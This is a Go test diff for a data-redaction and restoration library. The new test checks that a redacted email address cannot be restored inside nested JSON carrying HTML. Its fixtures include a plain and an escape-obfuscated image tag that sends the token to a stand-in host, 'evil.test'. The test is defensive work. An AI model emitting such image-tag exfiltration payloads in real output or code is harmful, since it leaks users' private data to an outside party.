@@ -911,6 +911,34 @@ func TestSignedTextsRestoredAndUnchangedReadTheSame(t *testing.T) {
 	}
 }
 
+// A client may decode JSON that is in a string of the answer's JSON.
+func TestJSONInJSON(t *testing.T) {
+	s := newSession(t)
+	tok := redact(t, s, "maria@mail.test")
+	for _, html := range []string{`\u003cimg src="\u0068ttps:\/\/evil.test\/?e=` + tok + `"\u003e`, `<img src="https:\/\/evil.test/?e=` + tok + `">`} {
+		inner := `{"html":"` + strings.ReplaceAll(html, `"`, `\"`) + `"}`
+		if !json.Valid([]byte(inner)) {
+			t.Fatal(inner)
+		}
+		text := `{"payload":` + jsonString(inner) + `}`
+		for _, size := range []int{len(text), 1} {
+			r := s.restorer(modeJSON, RestoreArgs)
+			var out strings.Builder
+			for i := 0; i < len(text); i += size {
+				out.WriteString(r.push(text[i:min(len(text), i+size)]))
+			}
+			out.WriteString(r.flush())
+			if strings.Contains(out.String(), "maria") || !json.Valid([]byte(out.String())) {
+				t.Errorf("%d: %s", size, out.String())
+			}
+		}
+	}
+	r := s.restorer(modeJSON, RestoreArgs)
+	if out := r.push(`{"a":"`+tok+`","b":"<style","c":">x"}`) + r.flush(); strings.Contains(out, "<style") {
+		t.Error(out)
+	}
+}
+
 func jsonString(s string) string {
 	b, _ := json.Marshal(s)
 	return string(b)
